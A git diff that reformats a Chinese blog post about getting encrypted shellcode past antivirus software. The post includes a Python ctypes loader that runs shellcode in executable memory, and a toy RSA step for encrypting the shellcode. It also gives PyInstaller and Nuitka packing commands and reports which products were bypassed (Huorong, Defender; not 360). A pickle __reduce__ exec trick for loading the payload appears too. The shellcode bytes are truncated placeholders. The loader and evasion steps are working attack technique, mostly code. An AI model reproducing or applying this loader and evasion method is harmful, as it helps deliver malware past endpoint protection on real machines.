@@ -7,40 +7,50 @@ link: https://blog.longersking.site/p/2024-08-04-shellcode/
 source: csdn
 original_url: https://blog.csdn.net/longwanlian/article/details/140914251
 ---
-
 ## 通过加密shellcode方式过安全软件拦截实验
 
 先说结论，笔者没成功过360
 
-- ### shellcode：
-  ```shell
+### shellcode：
+
+```shell
 Shellcode 是一段用于在目标系统上执行特定操作的机器码。它通常被用于利用软件漏洞，以获取对目标系统的控制权或执行特定的恶意行为。 Shellcode 可以执行诸如创建进程、提升权限、下载和执行其他恶意软件等操作。编写有效的 Shellcode 需要对目标系统的架构、内存布局和操作系统的特性有深入的了解。 在安全领域，研究人员和攻击者都会涉及到 Shellcode 的相关知识，前者用于发现和防范漏洞利用，后者则用于实施攻击。#通常是字节数组
 ```
+
   这里可以用cs或者msf等工具生成类似的shellcode用于去目标机器执行
-- ### 加密免杀：
-  ```
+
+### 加密免杀：
+
+```
 没做如何处理的shellcode特征码容易被杀毒软件监测，而加密免杀则是提前用加密算法对shellcode进行一次加密，再执行代码中则将加密后的shellcode进行解密，再执行。由于shellcode是加密后的，因此不容易被杀软本身所监测
 ```
-- ### 实验复现
+
+### 实验复现
+
   环境：宿主机Windows11 ,pycharm，cs，VMware搭建的windows10 2019未更新defender
   使用cs生成的shellcode
+
   ![在这里插入图片描述](https://blog.longersking.site/assets/5eecd07994f3691a.webp)
+
 - 对shellcode进行加密
-  ```cpp
+
+```cpp
 /* length: 893 bytes */
 unsigned char buf[] = "\xwc\x49\...\x85\xad";//这是不全的，实验复现时自己用工具生成
 ```
+
   加密算法：base64,AES，自定义
-  ```python
+
+```python
 def encrypt(public_key, plaintext):
-    e, n = public_key
-    cipher = [pow(byte, e, n) for byte in plaintext]
-    return (cipher)
+  e, n = public_key
+  cipher = [pow(byte, e, n) for byte in plaintext]
+  return (cipher)
 
 def decrypt(private_key, ciphertext):
-    d, n = private_key
-    plain = [pow(byte, d, n) for byte in ciphertext]
-    return bytes(plain)
+  d, n = private_key
+  plain = [pow(byte, d, n) for byte in ciphertext]
+  return bytes(plain)
 
 # 固定的公钥和私钥
 public_key = (65537, 3233)  # e 和 n
@@ -52,55 +62,65 @@ message = b"\xwc\x49\...\x85\xad"
 encrypted_msg = encrypt(public_key, message)
 print("加密后的消息:", encrypted_msg)
 ```
-  ```
+
+```
 假设加密后的结果为:b"adadaawda"
 ```
+
   放进执行器中
-  ```python
+
+```python
 def decrypt(private_key, ciphertext):
-    d, n = private_key
-    plain = [pow(byte, d, n) for byte in ciphertext]
-    return bytes(plain)
+  d, n = private_key
+  plain = [pow(byte, d, n) for byte in ciphertext]
+  return bytes(plain)
 
 def set_shellcode(buf):
-    # 加载shellcode
-    VirtualAlloc = ctypes.windll.kernel32.VirtualAlloc
-    RtlMoveMemory = ctypes.windll.kernel32.RtlMoveMemory
-    CreateThread = ctypes.windll.kernel32.CreateThread
-    WaitForSingleObject = ctypes.windll.kernel32.WaitForSingleObject
-    shellcode = bytearray(buf)
-    VirtualAlloc.restype = ctypes.c_void_p
-    p = VirtualAlloc(ctypes.c_int(0), ctypes.c_int(len(shellcode)), 0x3000, 0x00000040)
-    buf = (ctypes.c_char * len(shellcode)).from_buffer(shellcode)
-    RtlMoveMemory(ctypes.c_void_p(p), buf, ctypes.c_int(len(shellcode)))
-    h = CreateThread(ctypes.c_int(0), ctypes.c_int(0), ctypes.c_void_p(p), ctypes.c_int(0), ctypes.c_int(0), ctypes.pointer(ctypes.c_int(0)))  # 执行创建线程
-    WaitForSingleObject(ctypes.c_int(h), ctypes.c_int(-1))
+  # 加载shellcode
+  VirtualAlloc = ctypes.windll.kernel32.VirtualAlloc
+  RtlMoveMemory = ctypes.windll.kernel32.RtlMoveMemory
+  CreateThread = ctypes.windll.kernel32.CreateThread
+  WaitForSingleObject = ctypes.windll.kernel32.WaitForSingleObject
+  shellcode = bytearray(buf)
+  VirtualAlloc.restype = ctypes.c_void_p
+  p = VirtualAlloc(ctypes.c_int(0), ctypes.c_int(len(shellcode)), 0x3000, 0x00000040)
+  buf = (ctypes.c_char * len(shellcode)).from_buffer(shellcode)
+  RtlMoveMemory(ctypes.c_void_p(p), buf, ctypes.c_int(len(shellcode)))
+  h = CreateThread(ctypes.c_int(0), ctypes.c_int(0), ctypes.c_void_p(p), ctypes.c_int(0), ctypes.c_int(0), ctypes.pointer(ctypes.c_int(0)))  # 执行创建线程
+  WaitForSingleObject(ctypes.c_int(h), ctypes.c_int(-1))
 
 def main():
-    encrypt_buf = b"adadaawda"
-    buf = decrypt(private_key, encrypt_buf)
-    set_shellcode(buf)
+  encrypt_buf = b"adadaawda"
+  buf = decrypt(private_key, encrypt_buf)
+  set_shellcode(buf)
 ```
-  ```shell
+
+```shell
 #使用 pyinstaller生成exe文件
 pip install pyinstaller
 pyinstaller -w --onefile 执行器.py #-w生成的exe不会产生控制台，--onefile只生成一个文件
 ```
+
 - 直接丢入虚拟机中
-  ```
+
+```
 结果：尝试的base64，aes,自定义rsa算法均没绕过火绒，（360未测试），自定义rsa算法绕过defender，但运行后不久被杀
 ```
 
-- ### 这里改用其他工具打包exe,py2exe使用时需要dll依赖，没解决这个问题，改用Nuitka成功过火绒和defender
+### 这里改用其他工具打包exe,py2exe使用时需要dll依赖，没解决这个问题，改用Nuitka成功过火绒和defender
+
   Nuitka有点坑，要求下载mingw-gcc，但是它似乎不相信你下载的，哪怕拿他自己下载的链接地址下载也没用，这里就老实跟着它自己下载
   第二个坑点在于，如果你安装了微信小程序，微信小程序中的环境变量会和Nuitka有冲突这时候只需要修改微信小程序的环境变量名称即可
-  ```shell
+
+```shell
 笔者修改前C:\Program Files (x86)\Tencent\微信web开发者工具\dll
 #原来的文件夹路径也要改
 笔者修改后C:\Program Files (x86)\Tencent\微信web开发者工具\dll-bak
 ```
+
 - Nuitka命令
-  ```shell
+
+```shell
 #下载 
 pip install Nuitka
 --windows-disable-console   #不显示控制台窗口
@@ -143,9 +163,11 @@ pip install Nuitka
 nuitka --standalone --mingw64 --windows-disable-console set_shellcode.py
 ```
 
-- ### python反序列化
+### python反序列化
+
   利用__reduce__方法调用序列化的代码并且执行
-  ```python
+
+```python
 #编码
 import pickle
 import base64
@@ -166,9 +188,9 @@ WaitForSingleObject(ctypes.c_int(h), ctypes.c_int(-1))  # 检测线程创建事�
 
 class A(object):
 
-    def __reduce__(self):
+  def __reduce__(self):
 
-        return (exec, (shellcode,))
+      return (exec, (shellcode,))
 
 ret = pickle.dumps(A())
 ret_b64 = base64.b64encode(ret)
@@ -184,12 +206,14 @@ shellcode = bytes([pow(byte, d, n) for byte in shellcode_list])
 
 pickle.loads(base64.b64decode(shellcode))
 ```
+
   shellcode_list = [29,10]
   private_key = (2753, 3233)
   d, n = private_key
   shellcode = bytes([pow(byte, d, n) for byte in shellcode_list])
   pickle.loads(base64.b64decode(shellcode))
-  ```
+
+```
 
 这里用了自定义的rsa加密再编码了一次,但是依旧没有过360（和迪总做的的不一样啊）360变强了
 ```
